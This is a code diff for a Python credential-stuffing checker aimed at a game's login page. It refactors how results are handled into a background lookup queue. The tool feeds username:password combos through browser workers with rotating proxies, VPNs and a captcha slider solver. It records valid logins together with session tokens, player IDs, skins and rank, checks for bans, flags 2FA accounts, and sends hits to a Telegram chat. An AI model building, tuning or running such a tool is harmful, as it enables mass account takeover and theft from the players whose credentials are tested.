@@ -525,7 +525,7 @@ stats = {
     'rank_mythic': 0, 'rank_legend': 0, 'rank_epic': 0, 'rank_other': 0,
     'peak_skins': 0, 'peak_lvl': 0,
     'proxy_label': 'None', 'workers': 0, 'workers_total': 0, 'status': 'RUNNING',
-    'bytes_used': 0,
+    'bytes_used': 0, 'lookup_pending': 0,
 }
 
 _TUI_ACTIVE = False
@@ -1234,6 +1234,119 @@ async def _lookup_valid_info_async(dm, guid_int: int, sess: str, upas: str = "",
     if _res_info is None:
         _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}Full info failed/empty for GUID {guid_int} ({upas.split(':',1)[0]}){W}")
     return _res_info
+
+
+def _checked_plus_pending() -> int:
+    return int(stats.get('checked') or 0) + int(stats.get('lookup_pending') or 0)
+
+
+async def handle_result(kind: str, res_data: dict, user: str, passw: str, dec_d: dict, info_res=None) -> str | None:
+    iso_time = now()
+    if kind == 'VALID':
+        ban_reason = _extract_ban_reason(info_res)
+        if ban_reason:
+            append_line(FILES['INVALID'], f"{user}:{passw}|BANNED:{ban_reason}|{iso_time}")
+            stats['invalid'] += 1
+            print_result('INVALID', user, passw, f"BANNED ({ban_reason})")
+            return None
+        guid = dec_d.get('guid', '')
+        sess = dec_d.get('session', '')
+        name = dec_d.get('name', '')
+        bi_i = info_res.get('data', {}).get('basic_info', {}) if info_res and info_res.get('status') == 'success' else {}
+        gi_i = info_res.get('data', {}).get('game_info', {}) if info_res and info_res.get('status') == 'success' else {}
+        gid_s = f"{bi_i.get('player_id')}({bi_i.get('server')})" if bi_i.get('player_id') and bi_i.get('player_id') != 'Unknown' else ''
+        extra_tag = f"|ID:{gid_s}|Skin:{bi_i.get('skin_count', 0)}|Rank:{gi_i.get('current_rank', 'Unknown')}" if gid_s else (
+            "|WARN:BanUnchecked" if (INFO_OK and guid and sess and info_res is None) else ""
+        )
+        append_line(FILES['VALID'], f"{user}:{passw}|{sess}|{guid}|{name}|{iso_time}{extra_tag}")
+        full_card = info_res.get('full_card') if isinstance(info_res, dict) else None
+        if full_card:
+            append_line(FILES['FULL'], full_card.rstrip('\n'))
+            bucket = str(info_res.get('collector_bucket') or '').strip()
+            if bucket:
+                col_dir = os.path.join(OUTPUT_DIR, 'full_info_by_collector')
+                try:
+                    os.makedirs(col_dir, exist_ok=True)
+                    with open(os.path.join(col_dir, bucket), 'a', encoding='utf-8') as f_col:
+                        f_col.write(full_card.rstrip('\n') + '\n')
+                except OSError as e_col:
+                    dbg(f"collector write err ({bucket}): {e_col}")
+        stats['valid'] += 1
+        print_hit(user, passw, dec_d, info_res)
+        ci_i = info_res.get('data', {}).get('collector_info', {}) if isinstance(info_res, dict) else {}
+        col_s = ci_i.get('collector_tier', '')
+        extra_tg = f"\nID: <code>{esc_html(gid_s)}</code> · Skin: {bi_i.get('skin_count', 0)} · {esc_html(gi_i.get('current_rank', ''))}" if gid_s else ""
+        if col_s:
+            extra_tg += f"\nCollector: {esc_html(col_s)}"
+        return (
+            f"✅ <b>VALID</b>\n"
+            f"<code>{esc_html(user)}:{esc_html(passw)}</code>\n"
+            f"Session: <code>{esc_html(sess)}</code>\n"
+            f"GUID: {esc_html(guid)} · {esc_html(name)}{extra_tg}"
+        )
+    elif kind == 'OTP':
+        _raw_data = res_data.get('data')
+        masked_email = (
+            dec_d.get('email') or res_data.get('email')
+            or (_raw_data if isinstance(_raw_data, str) and '@' in _raw_data else None)
+            or (_raw_data.get('email') if isinstance(_raw_data, dict) else None)
+            or '?'
+        )
+        append_line(FILES['OTP'], f"{user}:{passw}|{masked_email}|{iso_time}")
+        stats['otp'] += 1
+        print_result('OTP', user, passw, f"Email: {masked_email}")
+        return f"🔑 <b>2FA / OTP</b>\n<code>{esc_html(user)}:{esc_html(passw)}</code>\nEmail: {esc_html(masked_email)}"
+    elif kind == 'INVALID':
+        append_line(FILES['INVALID'], f"{user}:{passw}|{iso_time}")
+        stats['invalid'] += 1
+        print_result('INVALID', user, passw, res_data.get('message', 'Wrong pass'))
+        return None
+    else:
+        why = res_data.get('message', kind)
+        append_line(FILES['ERR'], f"{user}:{passw}|{why}|{iso_time}")
+        stats['error'] += 1
+        print_result('ERR', user, passw, why)
+        return None
+
+
+async def _valid_lookup_worker(valid_lookup_q: asyncio.Queue, dm, wid: int = 0) -> None:
+    """Dedicated background consumer for VALID info/ban lookups so browser workers stay non-blocking."""
+    while True:
+        res_data, u, pw, dec_d = await valid_lookup_q.get()
+        tg_msg = None
+        try:
+            dec_d = dec_d if isinstance(dec_d, dict) else {}
+            guid = dec_d.get('guid', '')
+            sess = dec_d.get('session', '')
+            guid_int = int(guid) if str(guid).isdigit() else 0
+            try:
+                info_res = await _lookup_valid_info_async(dm, guid_int, sess, f"{u}:{pw}", wid=wid)
+            except asyncio.CancelledError:
+                raise
+            except Exception as ex:
+                dbg(f"lookup worker err ({u}): {ex}")
+                info_res = None
+            stats['checked'] += 1
+            try:
+                tg_msg = await handle_result('VALID', res_data, u, pw, dec_d, info_res=info_res)
+            except Exception as he:
+                dbg(f"lookup handle_result err ({u}): {he}")
+                tg_msg = None
+            print_progress()
+            if tg_msg:
+                try:
+                    await send_tg(tg_msg)
+                except asyncio.CancelledError:
+                    raise
+                except Exception as te:
+                    dbg(f"lookup send_tg err ({u}): {te}")
+        except asyncio.CancelledError:
+            raise
+        except Exception as ex:
+            dbg(f"lookup outer err ({u}): {ex}")
+        finally:
+            stats['lookup_pending'] = max(0, int(stats.get('lookup_pending') or 0) - 1)
+            valid_lookup_q.task_done()
 
 
 def print_hit(email, password, d, info=None):
@@ -2479,6 +2592,7 @@ def _build_status_snapshot(
             'workers_live': int(stats_dict.get('workers') or 0),
             'workers_total': int(stats_dict.get('workers_total') or 0),
             'bytes_used': int(stats_dict.get('bytes_used') or 0),
+            'lookup_pending': int(stats_dict.get('lookup_pending') or 0),
             'rank_mythic': int(stats_dict.get('rank_mythic') or 0),
             'rank_legend': int(stats_dict.get('rank_legend') or 0),
             'rank_epic': int(stats_dict.get('rank_epic') or 0),
@@ -4497,11 +4611,12 @@ WAVE_REFRESH_EVERY = 1000
 async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                      browser, dm, base_proxy_info=None, proxy_pool=None,
                      ensure_browser=None, browser_state=None, acct_retries=None,
-                     wave_limit: int = 0, wave_idx: int = 0, vpn_coord=None):
+                     wave_limit: int = 0, wave_idx: int = 0, vpn_coord=None,
+                     valid_lookup_q: asyncio.Queue | None = None):
     """
     1/2-tab worker per browser context with Direct Vue Bridge + Aliyun slider solver.
     """
-    if wave_limit and stats['checked'] >= wave_limit:
+    if wave_limit and _checked_plus_pending() >= wave_limit:
         return
     ctx              = None
     page             = None
@@ -4594,7 +4709,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
     async def open_context_and_page(max_attempts: int = 4, rotate_ip: bool = False) -> bool:
         """Open a new context on sticky proxy + navigate to login page."""
         nonlocal worker_epoch, ctx_vpn_epoch, ctx, page, page2, rot_user_info, cur_proxy_info, pool_idx, slider_cleared, ctx_counted, cur_browser, held_proxy_srv
-        if wave_limit and stats['checked'] >= wave_limit:
+        if wave_limit and _checked_plus_pending() >= wave_limit:
             return False
         if rotate_ip:
             worker_epoch += 1
@@ -4629,7 +4744,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                 and not browser_state['recycling']
                 and time.monotonic() >= browser_state.get('recycle_fail_until', 0.0)
                 and (browser_state.get('force_recycle') or (stats['checked'] - browser_state.get('born_chk', 0)) >= _recycle_chk)
-                and (not wave_limit or stats['checked'] < wave_limit - 15)
+                and (not wave_limit or _checked_plus_pending() < wave_limit - 15)
             ):
                 browser_state['recycling'] = True
                 browser_state['gate'].clear()
@@ -4661,7 +4776,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                     browser_state['gate'].set()
 
         for attempt in range(1, max_attempts + 1):
-            if wave_limit and stats['checked'] >= wave_limit:
+            if wave_limit and _checked_plus_pending() >= wave_limit:
                 return False
             if _VPNPOOL_CFG.get('api_lease_dead'):
                 return False
@@ -4888,74 +5003,6 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
         guid_int = int(guid) if str(guid).isdigit() else 0
         return await _lookup_valid_info_async(dm, guid_int, sess, upas, wid=wid)
 
-    async def handle_result(kind: str, res_data: dict, user: str, passw: str, dec_d: dict, info_res=None) -> str | None:
-        iso_time = now()
-        if kind == 'VALID':
-            ban_reason = _extract_ban_reason(info_res)
-            if ban_reason:
-                append_line(FILES['INVALID'], f"{user}:{passw}|BANNED:{ban_reason}|{iso_time}")
-                stats['invalid'] += 1
-                print_result('INVALID', user, passw, f"BANNED ({ban_reason})")
-                return None
-            guid = dec_d.get('guid', '')
-            sess = dec_d.get('session', '')
-            name = dec_d.get('name', '')
-            bi_i = info_res.get('data', {}).get('basic_info', {}) if info_res and info_res.get('status') == 'success' else {}
-            gi_i = info_res.get('data', {}).get('game_info', {}) if info_res and info_res.get('status') == 'success' else {}
-            gid_s = f"{bi_i.get('player_id')}({bi_i.get('server')})" if bi_i.get('player_id') and bi_i.get('player_id') != 'Unknown' else ''
-            extra_tag = f"|ID:{gid_s}|Skin:{bi_i.get('skin_count', 0)}|Rank:{gi_i.get('current_rank', 'Unknown')}" if gid_s else (
-                "|WARN:BanUnchecked" if (INFO_OK and guid and sess and info_res is None) else ""
-            )
-            append_line(FILES['VALID'], f"{user}:{passw}|{sess}|{guid}|{name}|{iso_time}{extra_tag}")
-            full_card = info_res.get('full_card') if isinstance(info_res, dict) else None
-            if full_card:
-                append_line(FILES['FULL'], full_card.rstrip('\n'))
-                bucket = str(info_res.get('collector_bucket') or '').strip()
-                if bucket:
-                    col_dir = os.path.join(OUTPUT_DIR, 'full_info_by_collector')
-                    try:
-                        os.makedirs(col_dir, exist_ok=True)
-                        with open(os.path.join(col_dir, bucket), 'a', encoding='utf-8') as f_col:
-                            f_col.write(full_card.rstrip('\n') + '\n')
-                    except OSError as e_col:
-                        dbg(f"collector write err ({bucket}): {e_col}")
-            stats['valid'] += 1
-            print_hit(user, passw, dec_d, info_res)
-            ci_i = info_res.get('data', {}).get('collector_info', {}) if isinstance(info_res, dict) else {}
-            col_s = ci_i.get('collector_tier', '')
-            extra_tg = f"\nID: <code>{esc_html(gid_s)}</code> · Skin: {bi_i.get('skin_count', 0)} · {esc_html(gi_i.get('current_rank', ''))}" if gid_s else ""
-            if col_s:
-                extra_tg += f"\nCollector: {esc_html(col_s)}"
-            return (
-                f"✅ <b>VALID</b>\n"
-                f"<code>{esc_html(user)}:{esc_html(passw)}</code>\n"
-                f"Session: <code>{esc_html(sess)}</code>\n"
-                f"GUID: {esc_html(guid)} · {esc_html(name)}{extra_tg}"
-            )
-        elif kind == 'OTP':
-            _raw_data = res_data.get('data')
-            masked_email = (
-                dec_d.get('email') or res_data.get('email')
-                or (_raw_data if isinstance(_raw_data, str) and '@' in _raw_data else None)
-                or (_raw_data.get('email') if isinstance(_raw_data, dict) else None)
-                or '?'
-            )
-            append_line(FILES['OTP'], f"{user}:{passw}|{masked_email}|{iso_time}")
-            stats['otp'] += 1
-            print_result('OTP', user, passw, f"Email: {masked_email}")
-            return f"🔑 <b>2FA / OTP</b>\n<code>{esc_html(user)}:{esc_html(passw)}</code>\nEmail: {esc_html(masked_email)}"
-        elif kind == 'INVALID':
-            append_line(FILES['INVALID'], f"{user}:{passw}|{iso_time}")
-            stats['invalid'] += 1
-            print_result('INVALID', user, passw, res_data.get('message', 'Wrong pass'))
-            return None
-        else:
-            why = res_data.get('message', kind)
-            append_line(FILES['ERR'], f"{user}:{passw}|{why}|{iso_time}")
-            stats['error'] += 1
-            print_result('ERR', user, passw, why)
-            return None
-
     async def _clear_otp_form(p):
         try:
             if LOGIN_PAGE.split('?', 1)[0] not in (p.url or ''):
@@ -4975,7 +5022,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
 
     async def _open_ready_ctx(max_tries: int = 3, rotate_ip: bool = False) -> bool:
         for t in range(max_tries):
-            if wave_limit and stats['checked'] >= wave_limit:
+            if wave_limit and _checked_plus_pending() >= wave_limit:
                 return False
             if (vpn_coord and vpn_coord.ovpn_failed) or _VPNPOOL_CFG.get('api_lease_dead'):
                 return False
@@ -5052,7 +5099,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
         p2_miss = 0
         try:
           while True:
-            if wave_limit and stats['checked'] >= wave_limit:
+            if wave_limit and _checked_plus_pending() >= wave_limit:
                 break
             if wid >= _PERF.target_workers:
                 close_idle = False
@@ -5069,7 +5116,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             ctx_cond.notify_all()
                 ok_slot = await _PERF.wait_for_slot(
                     wid,
-                    lambda: (combo_q.pending <= 0) or bool(wave_limit and stats['checked'] >= wave_limit) or bool(vpn_coord and vpn_coord.ovpn_failed) or bool(_VPNPOOL_CFG.get('api_lease_dead')),
+                    lambda: (combo_q.pending <= 0) or bool(wave_limit and _checked_plus_pending() >= wave_limit) or bool(vpn_coord and vpn_coord.ovpn_failed) or bool(_VPNPOOL_CFG.get('api_lease_dead')),
                 )
                 if not ok_slot:
                     break
@@ -5101,13 +5148,13 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             if p_tab is not None:
                                 my_gen = ctx_gen
                                 inflight_tabs += 1
-                            elif tab_idx == 1 and slider_cleared and (ctx_accts >= 1 or tab0_done) and not (wave_limit and stats['checked'] >= wave_limit):
+                            elif tab_idx == 1 and slider_cleared and (ctx_accts >= 1 or tab0_done) and not (wave_limit and _checked_plus_pending() >= wave_limit):
                                 can_create_p2 = True
                                 my_gen = ctx_gen
                                 inflight_tabs += 1
 
                     if need_recover_gen is not None:
-                        if wave_limit and stats['checked'] >= wave_limit:
+                        if wave_limit and _checked_plus_pending() >= wave_limit:
                             combo_q.put_nowait((u, pw))
                             requeued = True
                             combo_q.task_done()
@@ -5115,7 +5162,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             break
                         ok_ctx = await _recover_ctx(need_recover_gen, 'rotate')
                         if not ok_ctx:
-                            if wave_limit and stats['checked'] >= wave_limit:
+                            if wave_limit and _checked_plus_pending() >= wave_limit:
                                 combo_q.put_nowait((u, pw))
                                 requeued = True
                                 combo_q.task_done()
@@ -5145,7 +5192,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                                     ctx_cond.notify_all()
                             if page2 is not None:
                                 continue
-                        if wave_limit and stats['checked'] >= wave_limit:
+                        if wave_limit and _checked_plus_pending() >= wave_limit:
                             combo_q.put_nowait((u, pw))
                             requeued = True
                             combo_q.task_done()
@@ -5165,14 +5212,14 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                                 try:
                                     await asyncio.wait_for(
                                         ctx_cond.wait_for(
-                                            lambda: tab0_done or ctx_gen != stuck_gen or (wave_limit and stats['checked'] >= wave_limit)
+                                            lambda: tab0_done or ctx_gen != stuck_gen or (wave_limit and _checked_plus_pending() >= wave_limit)
                                         ),
                                         timeout=15.0,
                                     )
                                 except asyncio.TimeoutError:
                                     pass
                             p2_miss = 0
-                            if tab0_done or (wave_limit and stats['checked'] >= wave_limit):
+                            if tab0_done or (wave_limit and _checked_plus_pending() >= wave_limit):
                                 return
                             break
                         await asyncio.sleep(0.5)
@@ -5203,8 +5250,9 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                                 vpn_coord.record_ok()
                         elif vpn_coord and kind == 'INVALID':
                             vpn_coord.record_ok()
-                        dec_d = res_data.get('decrypted_data', {})
-                        info_res = await _lookup_player_valid(dec_d, f"{u}:{pw}") if kind == 'VALID' else None
+                        dec_d = res_data.get('decrypted_data') or {}
+                        if not isinstance(dec_d, dict):
+                            dec_d = {}
                         _acct_retries.pop(_norm_combo_key(u, pw), None)
                         if my_gen == ctx_gen:
                             ctx_accts += 1
@@ -5212,20 +5260,28 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             pk = (cur_proxy_info.get('server', ''), cur_proxy_info.get('username', ''))
                             if _PROXY_FAILS.get(pk, 0) > 0:
                                 _PROXY_FAILS[pk] = _PROXY_FAILS[pk] - 1
-                        stats['checked'] += 1
                         _PERF.mark_check()
                         _PERF.on_outcome('OK', time.monotonic() - t_try)
-                        try:
-                            tg_msg = await handle_result(kind, res_data, u, pw, dec_d, info_res=info_res)
-                        except Exception as he:
-                            dbg(f"w{wid} handle_result err: {he}")
-                            tg_msg = None
-                        combo_q.task_done()
-                        done_item = True
-                        print_progress()
-                        if tg_msg:
-                            await send_tg(tg_msg)
-                        if not (wave_limit and stats['checked'] >= wave_limit):
+                        if kind == 'VALID' and valid_lookup_q is not None:
+                            stats['lookup_pending'] += 1
+                            valid_lookup_q.put_nowait((res_data, u, pw, dec_d))
+                            combo_q.task_done()
+                            done_item = True
+                            print_progress()
+                        else:
+                            info_res = await _lookup_player_valid(dec_d, f"{u}:{pw}") if kind == 'VALID' else None
+                            stats['checked'] += 1
+                            try:
+                                tg_msg = await handle_result(kind, res_data, u, pw, dec_d, info_res=info_res)
+                            except Exception as he:
+                                dbg(f"w{wid} handle_result err: {he}")
+                                tg_msg = None
+                            combo_q.task_done()
+                            done_item = True
+                            print_progress()
+                            if tg_msg:
+                                await send_tg(tg_msg)
+                        if not (wave_limit and _checked_plus_pending() >= wave_limit):
                             if vpn_coord and vpn_coord.should_rotate_proactive(stats['checked']) and vpn_coord.epoch == seen_vpn_ep:
                                 pre_vpn_gen = ctx_gen
                                 if await vpn_coord.coordinate('proactive', seen_vpn_ep, browser_state, stats):
@@ -5302,7 +5358,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
                             raise RuntimeError(f"w{wid}_ctx_recovery_failed")
                         continue
 
-                    if wave_limit and stats['checked'] >= wave_limit:
+                    if wave_limit and _checked_plus_pending() >= wave_limit:
                         combo_q.put_nowait((u, pw))
                         requeued = True
                         combo_q.task_done()
@@ -5406,7 +5462,7 @@ async def run_worker(wid: int, combos: list, combo_q: asyncio.Queue,
         if wid >= _PERF.target_workers:
             if not await _PERF.wait_for_slot(
                 wid,
-                lambda: (combo_q.pending <= 0) or bool(wave_limit and stats['checked'] >= wave_limit) or bool(vpn_coord and vpn_coord.ovpn_failed) or bool(_VPNPOOL_CFG.get('api_lease_dead')),
+                lambda: (combo_q.pending <= 0) or bool(wave_limit and _checked_plus_pending() >= wave_limit) or bool(vpn_coord and vpn_coord.ovpn_failed) or bool(_VPNPOOL_CFG.get('api_lease_dead')),
             ):
                 return
         if not await _open_ready_ctx(max_tries=4):
@@ -6500,6 +6556,9 @@ async def async_main():
             super().task_done()
 
     combo_q = _TrackQueue()
+    valid_lookup_q = asyncio.Queue()
+    lookup_tasks: list[asyncio.Task] = []
+    stats['lookup_pending'] = 0
     _hb_task = None
     _api_hb_task = None
     activate_cloak_license(args.license_key)
@@ -6830,6 +6889,11 @@ async def async_main():
                     except RuntimeError:
                         pass
         _hb_task = asyncio.create_task(_tui_heartbeat())
+        _lookup_workers_n = min(24, max(8, NUM_CONTEXTS * 2)) if (INFO_OK and dm) else 4
+        lookup_tasks = [
+            asyncio.create_task(_valid_lookup_worker(valid_lookup_q, dm, wid=li))
+            for li in range(_lookup_workers_n)
+        ]
 
         # asyncio.Queue: thread-safe, avoids race conditions when multiple workers
         # pull combos concurrently (unlike a shared iterator/next()).
@@ -6842,7 +6906,7 @@ async def async_main():
         async def worker_with_restart(wid: int, p_info, wave_limit: int = 0, wave_idx: int = 0):
             MAX_CONSECUTIVE_FAILS = 10
             fail_count = 0
-            while (combo_q.pending > 0) and not (wave_limit and stats['checked'] >= wave_limit) and not (vpn_coord and vpn_coord.ovpn_failed) and not _VPNPOOL_CFG.get('api_lease_dead'):
+            while (combo_q.pending > 0) and not (wave_limit and _checked_plus_pending() >= wave_limit) and not (vpn_coord and vpn_coord.ovpn_failed) and not _VPNPOOL_CFG.get('api_lease_dead'):
                 started_at = time.time()
                 try:
                     cur_b = await ensure_browser(force_relaunch=(fail_count >= 6 and browser_state['active'] == 0))
@@ -6850,13 +6914,13 @@ async def async_main():
                         wid, queue, combo_q, cur_b, dm, p_info, live_pool,
                         ensure_browser=ensure_browser, browser_state=browser_state,
                         acct_retries=acct_retries, wave_limit=wave_limit, wave_idx=wave_idx,
-                        vpn_coord=vpn_coord,
+                        vpn_coord=vpn_coord, valid_lookup_q=valid_lookup_q,
                     )
-                    if combo_q.pending <= 0 or (wave_limit and stats['checked'] >= wave_limit) or (vpn_coord and vpn_coord.ovpn_failed) or _VPNPOOL_CFG.get('api_lease_dead'):
+                    if combo_q.pending <= 0 or (wave_limit and _checked_plus_pending() >= wave_limit) or (vpn_coord and vpn_coord.ovpn_failed) or _VPNPOOL_CFG.get('api_lease_dead'):
                         break  # wave finished / all items processed
-                    while combo_q.empty() and combo_q.pending > 0 and not (wave_limit and stats['checked'] >= wave_limit) and not (vpn_coord and vpn_coord.ovpn_failed) and not _VPNPOOL_CFG.get('api_lease_dead'):
+                    while combo_q.empty() and combo_q.pending > 0 and not (wave_limit and _checked_plus_pending() >= wave_limit) and not (vpn_coord and vpn_coord.ovpn_failed) and not _VPNPOOL_CFG.get('api_lease_dead'):
                         await asyncio.sleep(0.5)
-                    if combo_q.pending <= 0 or (wave_limit and stats['checked'] >= wave_limit) or (vpn_coord and vpn_coord.ovpn_failed) or _VPNPOOL_CFG.get('api_lease_dead'):
+                    if combo_q.pending <= 0 or (wave_limit and _checked_plus_pending() >= wave_limit) or (vpn_coord and vpn_coord.ovpn_failed) or _VPNPOOL_CFG.get('api_lease_dead'):
                         break
                 except asyncio.CancelledError:
                     raise  # propagate Ctrl+C
@@ -6871,7 +6935,7 @@ async def async_main():
                         else:
                             print_result('ERR', f"worker-{wid}", "sys", f"stopped:{str(e)[:15]}")
                         break
-                    if wave_limit and stats['checked'] >= wave_limit:
+                    if wave_limit and _checked_plus_pending() >= wave_limit:
                         break
                     if vpn_coord and vpn_coord.ovpn_failed or _VPNPOOL_CFG.get('api_lease_dead'):
                         break
@@ -6911,13 +6975,21 @@ async def async_main():
 
                 await asyncio.gather(*tasks)
 
+                if not (vpn_coord and vpn_coord.ovpn_failed) and not _VPNPOOL_CFG.get('api_lease_dead'):
+                    if not valid_lookup_q.empty() or stats.get('lookup_pending', 0) > 0:
+                        _drain_to = min(300.0, max(90.0, stats.get('lookup_pending', 0) * 5.0))
+                        try:
+                            await asyncio.wait_for(valid_lookup_q.join(), timeout=_drain_to)
+                        except asyncio.TimeoutError:
+                            pass
+
                 if (vpn_coord and vpn_coord.ovpn_failed) or _VPNPOOL_CFG.get('api_lease_dead'):
                     aborted_on_errors = True
                     break
                 if combo_q.pending <= 0:
                     work_finished = True
                     break
-                if stats['checked'] == checked_before or stats['checked'] < wave_limit:
+                if stats['checked'] == checked_before or _checked_plus_pending() < wave_limit:
                     aborted_on_errors = True
                     break
 
@@ -7002,6 +7074,21 @@ async def async_main():
                 await asyncio.wait_for(asyncio.gather(*_rot_tasks, return_exceptions=True), timeout=1.0)
             except BaseException:
                 pass
+        if lookup_tasks:
+            if not valid_lookup_q.empty() or stats.get('lookup_pending', 0) > 0:
+                try:
+                    await asyncio.wait_for(valid_lookup_q.join(), timeout=(2.0 if interrupted else 30.0))
+                except BaseException:
+                    pass
+            for _lt in lookup_tasks:
+                if not _lt.done():
+                    _lt.cancel()
+            try:
+                await asyncio.wait_for(asyncio.gather(*lookup_tasks, return_exceptions=True), timeout=1.0)
+            except BaseException:
+                pass
+            lookup_tasks = []
+            stats['lookup_pending'] = 0
         if _CACHE_DIRTY:
             _save_static_cache()
         stats['status'] = 'ABORTED' if (aborted_on_errors or (not interrupted and not work_finished)) else 'DONE'
